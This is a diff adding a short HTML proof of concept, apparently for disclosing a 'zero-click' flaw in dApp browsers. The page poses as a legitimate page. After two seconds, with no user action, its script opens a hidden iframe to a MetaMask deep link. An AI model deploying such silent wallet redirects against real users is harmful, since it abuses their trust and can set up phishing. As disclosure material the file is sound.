@@ -1,0 +1,20 @@
+<!doctype html>
+<html>
+  <head>
+    <title>Zero-Click PoC</title>
+  </head>
+  <body>
+    <h1>Legitimate-looking page</h1>
+    <p>This page silently redirects to MetaMask in vulnerable dApp browsers.</p>
+
+    <script>
+      // Fires automatically — no user gesture required
+      setTimeout(function () {
+        var iframe = document.createElement('iframe')
+        iframe.style.display = 'none'
+        iframe.src = 'metamask://dapp/https://app.uniswap.org'
+        document.body.appendChild(iframe)
+      }, 2000)
+    </script>
+  </body>
+</html>
